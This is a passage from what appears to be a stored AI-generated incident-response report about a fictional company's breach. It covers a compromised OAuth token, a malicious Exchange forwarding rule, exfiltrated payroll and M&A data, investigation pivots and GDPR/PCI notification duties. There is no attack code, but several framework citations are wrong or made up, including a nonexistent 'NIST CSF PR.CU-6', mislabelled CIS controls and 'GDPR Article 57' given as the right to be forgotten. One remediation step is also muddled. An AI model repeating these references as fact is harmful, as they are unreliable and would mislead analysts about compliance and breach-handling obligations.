M&A and payroll data totaling 1.4 GB via a compromised OAuth token, bypassing Conditional Access controls to establish persistent access from an \"Impossible Travel\" location (Bucharest vs. Hong Kong login). This indicates active lateral movement within the cloud environment.\n\n---\n\n## Manual Analyst Investigation Pivots\n\nBased on the provided evidence and framework references, the following investigation pivots are recommended:\n\n1.  **OAuth Token & Consent Audit**\n    *   **Action:** Query Entra ID (Azure AD) for `DocumentSyncHelper` application registration details. Verify if this app was registered with \"User Consent\" enabled or if it is a \"Service Principal\" account.\n    *   **Framework Reference:** **CIS Controls 6.1 (Access Control)** & **GDPR Art.5 (Purpose Limitation)**.\n    *   **Goal:** Determine if the OAuth consent granted to `DocumentSyncHelper` was explicit and for legitimate business purposes, or if it was obtained via coercion or unauthorized means.\n\n2.  **Conditional Access Bypass Verification**\n    *   **Action:** Review Entra ID Conditional Access policies associated with the compromised account (`cfo@acmefin.com`). Specifically check for any \"Legacy IMAP4\" or \"Basic Auth\" bypass rules that were active at `2026-12-12T02:11:09Z`.\n    *   **Framework Reference:** **CIS Controls 7.3 (Access Control)** & **NIST CSF PR.AC-5**.\n    *   **Goal:** Confirm the attacker successfully bypassed MFA and Conditional Access policies to gain initial access, validating the \"Impossible Travel\" claim in the logs.\n\n3.  **Exchange Rule Tampering**\n    *   **Action:** Audit the `ArchiveInvoices` rule definition within Exchange Online. Verify if this rule was created by an unauthorized user or script with elevated privileges (e.g., via PowerShell). Check for any recent modifications to the rule's destination address (`billing-audit@protonmail-secure-verify.cc`).\n    *   **Framework Reference:** **CIS Controls 8.2 (Configuration Management)** & **NIST CSF PR.CU-6**.\n    *   **Goal:** Determine if the rule modification was authorized or indicative of a compromised admin account being used to create this malicious rule.\n\n4.  **Data Exfiltration Vector Analysis**\n    *   **Action:** Investigate the `FileDownloaded` event in SharePoint Audit logs for the specific file names and content hashes associated with the \"1.4 GB total\" payload. Correlate these files against known M&A and payroll datasets to identify sensitive data types (e.g., PII, financial records).\n    *   **Framework Reference:** **GDPR Art.5 (Data Minimization)** & **PCI DSS Req3.5**.\n    *   **Goal:** Assess the scope of data exposure and verify if the files contain personally identifiable information (PII) or cardholder data requiring immediate breach notification obligations under GDPR/PCI DSS.\n\n---\n\n## Regulatory & GDPR Breach Notification Implications\n\n### Assessment: High Risk / Immediate Action Required\nThe incident involves the potential exfiltration of **payroll data** and **M&A documents**, which are classified as sensitive personal data or financial records depending on the specific classification within the organization's policy.\n\n*   **GDPR Art.5 Compliance:** The controller (`acmefin.onmicrosoft.com`) is responsible for demonstrating compliance with principles such as **Data Minimization** (Art. 5(1)) and **Integrity/Confidentiality**.\n    *   **Implication:** If the 1.4 GB payload contains identifiable payroll data, the organization must immediately assess if this constitutes a \"breach\" under Article 33 of the GDPR. Given the volume and sensitivity (financial records), this likely triggers an immediate breach notification obligation to the supervisory authority within 72 hours of discovery.\n*   **PCI DSS Req3.5:** If any payroll data contains cardholder information, the organization must ensure that PANs are rendered unreadable wherever stored. The exfiltration event suggests a failure in this control during the transfer phase.\n\n### Immediate Remediation Steps (Non-Live)\n1.  **Isolate Account:** Immediately revoke access for `cfo@acmefin.com` and any associated service principals (`DocumentSyncHelper`).\n2.  **Data Containment:** Block outbound traffic from the attacker IP (91.214.124.88) to all Exchange Online and SharePoint endpoints via firewall rules or Azure Security Center policies.\n3.  **Forensic Analysis:** Perform a forensic image of the compromised account's mailbox and associated shares (`SharePoint_Audit`) to preserve evidence for potential legal proceedings under GDPR Article 57 (Right to be Forgotten).\n\n---\n\n## Next Pivots for Analyst\n*   **Verify OAuth Consent Scope:** Confirm if `DocumentSyncHelper` was explicitly granted \"Mail.ReadWrite\" permissions or if it is a service principal with broader scope.\n*   **Cross-Reference IP Reputation:** Run the attacker IP (91.214.124.88) through an external threat intelligence feed to identify associated malware families or previous compromise vectors.\n*   **Scope Data Classification:** Determine the specific classification of the 312 files downloaded to ensure they meet GDPR/PCI DSS breach notification thresholds before notifying authorities.\n\n**Note on Deployment Capabilities:** This analysis is based solely on the provided configuration and incident log data. It does not perform live network scanning, malware sandboxing, or packet capture analysis. All collection steps (querying Entra ID logs, auditing Exchange rules) must be executed manually by the analyst to ensure compliance with security program governance standards."
+    }
+  ]
+}
